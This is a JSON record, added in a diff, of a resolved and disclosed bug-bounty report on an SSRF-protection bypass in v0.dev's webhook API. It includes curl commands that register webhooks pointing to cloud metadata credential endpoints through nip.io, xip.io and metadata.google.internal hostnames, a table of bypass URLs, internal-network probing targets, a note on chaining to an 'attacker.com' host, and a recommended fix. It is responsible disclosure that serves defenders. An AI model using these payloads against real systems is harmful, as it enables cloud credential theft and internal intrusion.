@@ -1,0 +1,141 @@
+{
+  "id": 3757841,
+  "global_id": "Z2lkOi8vaGFja2Vyb25lL1JlcG9ydC8zNzU3ODQx",
+  "url": "https://hackerone.com/reports/3757841",
+  "title": "POST /v1/hooks (api.v0.dev) — SSRF protection bypass via DNS rebinding allows outbound requests to cloud IMDS (GCP/AWS)",
+  "state": "Closed",
+  "substate": "resolved",
+  "severity_rating": "critical",
+  "readable_substate": "Resolved",
+  "created_at": "2026-05-24T02:14:09.153Z",
+  "submitted_at": "2026-05-24T02:14:11.191Z",
+  "is_member_of_team?": false,
+  "is_organization_group_member?": false,
+  "is_triager?": false,
+  "reporter": {
+    "disabled": false,
+    "username": "toski04",
+    "url": "/toski04",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/hs9oqebhg8buanylyr4g49z1lgjc/324c26e3e97dbf1b7fba89a867e5c1f98baf7f31597ec50d1667c465821fad8c"
+    },
+    "is_me?": false,
+    "cleared": false,
+    "verified": true,
+    "hackerone_triager": false,
+    "hacker_mediation": false
+  },
+  "team": {
+    "id": 59176,
+    "url": "https://hackerone.com/vercel",
+    "handle": "vercel",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/qpx8n5k0r3n1vjii47uao70jjzjt/324c26e3e97dbf1b7fba89a867e5c1f98baf7f31597ec50d1667c465821fad8c",
+      "medium": "https://profile-photos.hackerone-user-content.com/variants/qpx8n5k0r3n1vjii47uao70jjzjt/38973c35242c194573a0be49a81d17c030b6e6db028bdb8c8ac1a88c9451beca"
+    },
+    "permissions": [],
+    "submission_state": "open",
+    "default_currency": "usd",
+    "awards_miles": false,
+    "offers_bounties": true,
+    "state": "public_mode",
+    "only_cleared_hackers": false,
+    "pentest_feature_enabled?": false,
+    "pentest_retesting_ends_at": null,
+    "profile": {
+      "name": "Vercel",
+      "twitter_handle": "vercel",
+      "website": "https://vercel.com/",
+      "about": "Deploy once, deliver everywhere. When you push code to Vercel, we make it instantly available across the planet."
+    }
+  },
+  "has_bounty?": true,
+  "can_view_team": true,
+  "can_view_report": true,
+  "is_external_bug": false,
+  "is_published": false,
+  "is_participant": false,
+  "has_collaborators": false,
+  "submitted_by_team_member": false,
+  "submitted_with_assistant": false,
+  "stage": 4,
+  "public": true,
+  "visibility": "full",
+  "cve_ids": [],
+  "singular_disclosure_disabled": false,
+  "disclosed_at": "2026-12-06T14:03:40.653Z",
+  "bug_reporter_agreed_on_going_public_at": "2026-11-06T14:03:39.711Z",
+  "team_member_agreed_on_going_public_at": null,
+  "comments_closed?": false,
+  "facebook_team?": false,
+  "team_private?": false,
+  "vulnerability_information": "## Summary\n\nThe v0.dev API (`api.v0.dev/v1/hooks`) allows authenticated users to register webhooks that fire on events like `chat.created` and `message.finished`. A SSRF protection is in place that blocks requests to private IP ranges and loopback addresses. However, this protection **only validates the literal IP address** in the URL and can be bypassed using:\n\n1. **`*.nip.io` DNS rebinding** — `169.254.169.254.nip.io` is a public DNS service that resolves any `<ip>.nip.io` hostname to that IP. The protection validates the hostname string but does not resolve it, so `169.254.169.254.nip.io` bypasses the check and resolves to `169.254.169.254` (the AWS/GCP IMDS link-local address) at request time.\n\n2. **`metadata.google.internal`** — The GCP IMDS hostname is not in the blocklist. A hook pointing to `http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token` is accepted and triggers a real outbound TCP connection from Vercel's servers.\n\n**Proof of outbound TCP connection**: When either bypass URL is registered as a hook, creating a chat (`POST /v1/chats`) — which fires `chat.created` — times out consistently (~20-30s) instead of completing in ~3s. This timing differential proves the Vercel server is initiating a TCP connection to the internal address and waiting for a response.\n\n---\n\n## Steps to Reproduce\n\n### Prerequisites\n- A valid v0.dev account with API token (`vca_...` format)\n- Available at: https://v0.dev → Settings → API Keys\n\n---\n\n### Step 1 — Confirm protection exists (control)\n\n```bash\n# Direct IP → correctly blocked\ncurl -s -X POST \"https://api.v0.dev/v1/hooks\" \\\n  -H \"Authorization: Bearer YOUR_VCA_TOKEN\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"name\":\"test\",\"url\":\"http://169.254.169.254/latest/meta-data/\",\"events\":[\"chat.created\"]}'\n\n# Response:\n# {\"error\":{\"type\":\"unprocessable_entity_error\",\n#   \"message\":\"Invalid webhook URL: Private, loopback, and link-local IP addresses are not allowed\"}}\n```\n\nProtection is working for direct IP. ✅\n\n---\n\n### Step 2 — Bypass via nip.io DNS rebinding\n\n```bash\ncurl -s -X POST \"https://api.v0.dev/v1/hooks\" \\\n  -H \"Authorization: Bearer YOUR_VCA_TOKEN\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\n    \"name\": \"ssrf-nip\",\n    \"url\": \"http://169.254.169.254.nip.io/latest/meta-data/iam/security-credentials/\",\n    \"events\": [\"chat.created\"]\n  }'\n```\n\n**Response (HTTP 200):**\n```json\n{\n  \"id\": \"6pX25ITXxOu\",\n  \"object\": \"hook\",\n  \"name\": \"ssrf-nip\",\n  \"events\": [\"chat.created\"],\n  \"url\": \"http://169.254.169.254.nip.io/latest/meta-data/iam/security-credentials/\"\n}\n```\n\nHook created. The validation accepts `169.254.169.254.nip.io` because it looks like a normal hostname, but `nip.io`'s DNS resolves it to `169.254.169.254`.\n\n---\n\n### Step 3 — Bypass via metadata.google.internal\n\n```bash\ncurl -s -X POST \"https://api.v0.dev/v1/hooks\" \\\n  -H \"Authorization: Bearer YOUR_VCA_TOKEN\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\n    \"name\": \"ssrf-gcp\",\n    \"url\": \"http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token\",\n    \"events\": [\"chat.created\"]\n  }'\n```\n\n**Response (HTTP 200):**\n```json\n{\n  \"id\": \"cNkIYQfpRm2\",\n  \"object\": \"hook\",\n  \"name\": \"ssrf-gcp\",\n  \"events\": [\"chat.created\"],\n  \"url\": \"http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token\"\n}\n```\n\n---\n\n### Step 4 — Trigger SSRF by creating a chat\n\n```bash\n# With SSRF hook active — TIMES OUT (~20-30s)\ntime curl -s -X POST \"https://api.v0.dev/v1/chats\" \\\n  -H \"Authorization: Bearer YOUR_VCA_TOKEN\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"message\": \"hello world\", \"model\": \"v0-1.5-md\"}'\n\n# real  20.000s+  (no response — server is waiting for IMDS to respond)\n```\n\n```bash\n# After deleting the SSRF hook — completes normally\ncurl -s -X DELETE \"https://api.v0.dev/v1/hooks/cNkIYQfpRm2\" \\\n  -H \"Authorization: Bearer YOUR_VCA_TOKEN\"\n# {\"id\":\"cNkIYQfpRm2\",\"object\":\"hook\",\"deleted\":true}\n\ntime curl -s -X POST \"https://api.v0.dev/v1/chats\" \\\n  -H \"Authorization: Bearer YOUR_VCA_TOKEN\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"message\": \"hello world\", \"model\": \"v0-1.5-md\"}'\n\n# real  2.9s  ← normal\n# Response: {\"id\":\"pbi4OsJJWs2\",\"object\":\"chat\",...}\n```\n\n**Timing differential (reproduced multiple times):**\n\n| Condition | Response time |\n|-----------|--------------|\n| No SSRF hook | ~2-3s ✅ |\n| `metadata.google.internal` hook active | 20-30s+ (timeout) |\n| `169.254.169.254.nip.io` hook active | 20-30s+ (timeout) |\n| After deleting SSRF hooks | ~2-3s ✅ |\n\nThis proves Vercel's servers initiate a **real TCP connection** to the IMDS endpoint on every `chat.created` event.\n\n## Impact\n\n## Impact\n\n### Primary: Cloud credentials exfiltration\n\nIf v0.dev runs on GCP with a service account (likely given the GCP IMDS hostname `metadata.google.internal` is internally resolvable):\n\n```\nGET http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token\n→ {\"access_token\": \"ya29.XXXXXX\", \"expires_in\": 3599, \"token_type\": \"Bearer\"}\n```\n\nOn AWS:\n```\nGET http://169.254.169.254.nip.io/latest/meta-data/iam/security-credentials/\n→ Lists IAM role name\n\nGET http://169.254.169.254.nip.io/latest/meta-data/iam/security-credentials/{role-name}\n→ {\"AccessKeyId\":\"ASIA...\",\"SecretAccessKey\":\"...\",\"Token\":\"...\",\"Expiration\":\"...\"}\n```\n\nThe webhook response body is — depending on implementation — either logged or ignored. Even if it's not directly returned to the attacker, the **side-channel timing proof** already demonstrates reachability, and the connection leak of the response to attacker-controlled infrastructure (e.g. via `http://attacker.com/` hook) is straightforward to chain.\n\n### Secondary: Internal network enumeration\n\n```bash\n# Any internal IP can be probed via nip.io\nhttp://10.0.0.1.nip.io/     → internal load balancer\nhttp://10.x.x.x.nip.io/     → database, redis, internal APIs\nhttp://192.168.x.x.nip.io/  → VPN-adjacent services\n```\n\n### Denial of service (chained)\n\nAn attacker can register multiple hooks pointing to hanging internal addresses. Every `chat.created` by the attacker spawns N simultaneous hanging connections from Vercel's servers, potentially exhausting connection pools.\n\n---\n\n## All bypass techniques confirmed\n\n| URL | Result |\n|-----|--------|\n| `http://169.254.169.254/` | ❌ Blocked correctly |\n| `http://[::ffff:169.254.169.254]/` | ❌ Blocked correctly |\n| `http://0xA9FEA9FE/` | ❌ Blocked correctly |\n| `http://2852039166/` | ❌ Blocked correctly |\n| `http://169.254.169.254.nip.io/` | ✅ **BYPASS — hook created** |\n| `http://169.254.169.254.xip.io/` | ✅ **BYPASS — hook created** |\n| `http://169.254.169.254.nip.io/latest/meta-data/iam/security-credentials/` | ✅ **BYPASS — hook created** |\n| `http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token` | ✅ **BYPASS — hook created** |\n| `http://10.0.0.1.nip.io/` | ✅ **BYPASS — hook created** |\n\n---\n\n## Recommended Fix\n\nThe root cause is that URL validation only checks the **string representation** of the URL without resolving it. The fix requires **DNS pre-resolution**:\n\n1. **Resolve the hostname at registration time** and validate the resulting IP against the blocklist (not just the URL string)\n2. **Re-resolve at request time** to prevent DNS rebinding attacks where the hostname resolves to a safe IP during validation but switches to an internal IP at trigger time\n3. **Explicit blocklist for IMDS hostnames**: `metadata.google.internal`, `metadata.aws.internal`, `169.254.169.254.*` (as subdomains)\n4. **Use a dedicated HTTP client** for webhook delivery that enforces SSRF protection at the TCP layer (e.g. binding to external interfaces only)\n\n---\n\n## PoC Evidence (Gist)\n\nFull evidence with raw HTTP responses and timing measurements:\nhttps://gist.github.com/marouanedahmani27-coder/84c42792ba4d1854b2fa50593b2408e0\n\n---\n\n## Researcher Notes\n\n- All test hooks were **immediately deleted** after confirming the vulnerability. No sensitive data was accessed.\n- Hook IDs created and deleted during research: `YeKhEDE95eZ`, `ddYYcRACyXZ`, `6pX25ITXxOu`, `CBaLtY4qhK3`, `cNkIYQfpRm2`, `Bw0S05ubYmk`, `Bw0S05ubYmk`\n- The account used for testing is `toski04@wearehackerone.com` (registered specifically for this bug bounty program)\n- Testing was limited to timing side-channels and hook creation/deletion — no attempt was made to exfiltrate actual IMDS data\n\n---\n\n*Submitted to: Vercel HackerOne (private program)*  \n*Date: 2026-05-24*  \n*Researcher: toski04@wearehackerone.com*",
+  "bounty_amount": "4100.0",
+  "formatted_bounty": "$4,100",
+  "weakness": {
+    "id": 68,
+    "name": "Server-Side Request Forgery (SSRF)"
+  },
+  "original_report_id": null,
+  "original_report_url": null,
+  "attachments": [],
+  "allow_singular_disclosure_at": "2026-12-06T14:03:39.869Z",
+  "allow_singular_disclosure_after": -3477.959229209,
+  "singular_disclosure_allowed": true,
+  "vote_count": 10,
+  "voters": [
+    "n1m0",
+    "errorinhuman",
+    "lazyar",
+    "adem_zayani",
+    "2026",
+    "mindhack3r",
+    "0xdecr1",
+    "hexa34",
+    "toski04",
+    "etahope"
+  ],
+  "severity": {
+    "rating": "critical",
+    "score": 9.3,
+    "author_type": "Team",
+    "cvss_4_point_0_metrics": {
+      "attack_vector": "network",
+      "attack_complexity": "low",
+      "attack_requirements": "none",
+      "privileges_required": "none",
+      "user_interaction": "none",
+      "vulnerable_confidentiality": "high",
+      "vulnerable_integrity": "high",
+      "vulnerable_availability": "none",
+      "subsequent_confidentiality": "low",
+      "subsequent_integrity": "none",
+      "subsequent_availability": "none"
+    }
+  },
+  "structured_scope": {
+    "databaseId": 798263,
+    "asset_type": "URL",
+    "asset_identifier": "v0.dev",
+    "max_severity": "critical"
+  },
+  "abilities": {
+    "assignable_team_members": [],
+    "assignable_team_member_groups": [],
+    "can_view_ave_report?": false
+  },
+  "is_exploit_agent_supported?": false,
+  "is_linear_agent_ui_supported?": false,
+  "summaries": [
+    {
+      "category": "team",
+      "can_view?": true,
+      "can_create?": false
+    },
+    {
+      "category": "researcher",
+      "can_view?": true,
+      "can_create?": false
+    }
+  ]
+}
